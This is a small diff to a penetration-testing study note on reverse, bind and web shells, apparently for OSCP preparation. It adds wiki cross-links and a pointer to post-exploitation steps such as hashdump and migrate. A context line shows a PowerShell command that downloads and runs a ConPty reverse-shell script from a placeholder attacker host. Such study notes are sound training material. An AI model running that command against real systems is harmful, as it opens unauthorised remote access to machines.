@@ -1,6 +1,6 @@
 # Shells — Reverse Shells, Bind Shells, Web Shells
 
-Related: [[post_exploitation]] (stabilising in depth) · [[metasploit_msfvenom]] (generating payloads) · [[file_transfers]]
+Related: [[post_exploitation]] (stabilising in depth) · [[metasploit_msfvenom]] (generating payloads) · [[file_transfers]] · [[burpsuite]]
 
 > **📚 Sources to keep open**
 > 
@@ -780,6 +780,8 @@ IEX(IWR http://ATTACKER_IP:8000/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke
 ---
 
 ### Shell → Meterpreter
+
+What to do once you have it (hashdump, migrate, local exploits) → [[metasploit_post]].
 
 ⚠️ **OSCP: one-use Metasploit** — keep plain shells unless this is your Metasploit machine.
 
